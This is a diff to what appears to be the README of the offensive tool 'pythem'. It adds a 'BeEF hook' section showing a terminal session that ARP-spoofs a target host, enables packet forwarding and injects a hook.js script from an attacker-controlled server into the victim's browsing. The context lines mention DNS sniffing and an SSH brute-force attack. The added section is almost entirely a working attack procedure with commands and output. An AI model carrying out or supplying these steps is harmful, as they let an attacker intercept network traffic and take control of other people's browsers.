@@ -35,6 +35,25 @@
   pythem> sniff dns
 ```
 
+##Inject BeEF hook
+  
+  - Start BeEF xss framework and get the hook script url
+
+```
+  pythem> set interface wlan0
+  pythem> set target 192.168.1.8
+  pythem> set gateway 192.168.1.1
+  pythem> arpspoof start
+  [*] Iptables redefined
+  [*] Setting the packet forwarding.
+  [+] ARP spoofing initialized.
+  pythem> inject start
+  [+] Enter the domain to inject the script: www.google.com
+  [+] Enter the script source: http://192.168.1.6:3000/hook.js
+  [+] Injection URL - http://192.168.1.6:80
+  [+] Script Injected on:  ('192.168.1.8', 34310)
+```
+
 #SSH Brute-Force attack
 
 ```
